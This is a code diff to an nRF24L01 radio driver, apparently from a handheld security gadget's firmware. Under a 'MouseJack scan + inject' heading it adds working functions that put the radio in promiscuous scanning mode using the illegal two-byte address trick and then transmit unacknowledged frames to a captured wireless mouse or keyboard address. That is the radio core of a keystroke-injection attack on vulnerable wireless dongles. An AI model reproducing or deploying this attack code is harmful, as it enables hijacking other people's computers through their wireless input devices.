@@ -29,13 +29,18 @@ static const uint8_t REG_RF_CH = 0x05;
 static const uint8_t REG_RF_SETUP = 0x06;
 static const uint8_t REG_STATUS = 0x07;
 static const uint8_t REG_RPD = 0x09; // received power detector (+ models)
+static const uint8_t REG_SETUP_RETR = 0x04;
 static const uint8_t REG_RX_ADDR_P0 = 0x0A;
-static const uint8_t REG_RX_PW_P0 = 0x11;
+static const uint8_t REG_RX_ADDR_P1 = 0x0B; // P2..P5 follow at 0x0C..0x0F
+static const uint8_t REG_TX_ADDR = 0x10;
+static const uint8_t REG_RX_PW_P0 = 0x11; // P1..P5 follow at 0x12..0x16
 static const uint8_t REG_SETUP_AW = 0x03;
 static const uint8_t REG_FIFO_STATUS = 0x17;
 // Commands.
 static const uint8_t R_RX_PAYLOAD = 0x61;
+static const uint8_t W_TX_PAYLOAD = 0xA0;
 static const uint8_t FLUSH_RX = 0xE2;
+static const uint8_t FLUSH_TX = 0xE1;
 
 void setPins(int ce, int csn) {
     s_ce = ce;
@@ -215,6 +220,80 @@ void stopRadio() {
     configBus();
     ce(false);
     writeReg(REG_CONFIG, 0x00); // power down
+    releaseBus();
+}
+
+// ---- MouseJack scan + inject -------------------------------------------
+bool beginMouseScan(int ch) {
+    if (!s_present) return false;
+    configBus();
+    ce(false);
+    writeReg(REG_CONFIG, 0x00);   // power down, CRC off
+    writeReg(REG_EN_AA, 0x00);    // no auto-ack
+    writeReg(REG_SETUP_AW, 0x00); // 2-byte "illegal" address width
+    writeReg(REG_RF_SETUP, 0x0E); // 2 Mbps, max PA
+    writeReg(REG_SETUP_RETR, 0x00);
+    // Six noise reading pipes (Bastille/Bruce set) to catch more alignments.
+    uint8_t p0[2] = {0x55, 0x55}, p1[2] = {0xAA, 0xAA};
+    writeRegN(REG_RX_ADDR_P0, p0, 2);
+    writeRegN(REG_RX_ADDR_P1, p1, 2);
+    writeReg(REG_RX_ADDR_P1 + 1, 0xA0); // P2
+    writeReg(REG_RX_ADDR_P1 + 2, 0xAB); // P3
+    writeReg(REG_RX_ADDR_P1 + 3, 0xAC); // P4
+    writeReg(REG_RX_ADDR_P1 + 4, 0xAD); // P5
+    writeReg(REG_EN_RXADDR, 0x3F);      // enable all six pipes
+    for (uint8_t i = 0; i < 6; i++) writeReg(REG_RX_PW_P0 + i, 32);
+    writeReg(REG_RF_CH, (uint8_t)(ch & 0x7F));
+    writeReg(REG_STATUS, 0x70);
+    cmd(FLUSH_RX);
+    writeReg(REG_CONFIG, 0x03); // PWR_UP | PRIM_RX, CRC off
+    delayMicroseconds(150);
+    ce(true);
+    releaseBus();
+    return true;
+}
+
+void beginMouseTx(const uint8_t addr[5], int ch) {
+    if (!s_present || !addr) return;
+    configBus();
+    ce(false);
+    writeReg(REG_CONFIG, 0x02);   // PWR_UP | PRIM_TX, CRC off
+    writeReg(REG_EN_AA, 0x00);    // no auto-ack (we send no-ack frames)
+    writeReg(REG_SETUP_AW, 0x03); // 5-byte address width
+    writeReg(REG_RF_SETUP, 0x0E); // 2 Mbps, max PA
+    writeReg(REG_SETUP_RETR, 0x00);
+    writeRegN(REG_TX_ADDR, addr, 5);
+    writeRegN(REG_RX_ADDR_P0, addr, 5);
+    writeReg(REG_RF_CH, (uint8_t)(ch & 0x7F));
+    writeReg(REG_STATUS, 0x70);
+    cmd(FLUSH_TX);
+    delayMicroseconds(150);
+    releaseBus();
+}
+
+void mouseTx(const uint8_t *buf, uint8_t len, int repeats) {
+    if (!s_present || !buf || len == 0) return;
+    if (len > 32) len = 32;
+    configBus();
+    for (int r = 0; r < repeats; r++) {
+        writeReg(REG_STATUS, 0x30); // clear TX_DS | MAX_RT
+        cmd(FLUSH_TX);
+        // Auto-ack is globally off, so a plain W_TX_PAYLOAD transmits without
+        // waiting for an acknowledgement -- no need for the NOACK command that
+        // some nRF24 clones gate behind FEATURE/ACTIVATE.
+        csn(false);
+        xfer(W_TX_PAYLOAD);
+        for (uint8_t i = 0; i < len; i++) xfer(buf[i]);
+        csn(true);
+        ce(true);
+        delayMicroseconds(15); // >10us CE high starts the transmission
+        ce(false);
+        uint32_t t0 = micros();
+        while (!(readReg(REG_STATUS) & 0x20)) { // wait TX_DS
+            if (micros() - t0 > 1500) break;
+        }
+        writeReg(REG_STATUS, 0x20);
+    }
     releaseBus();
 }
 
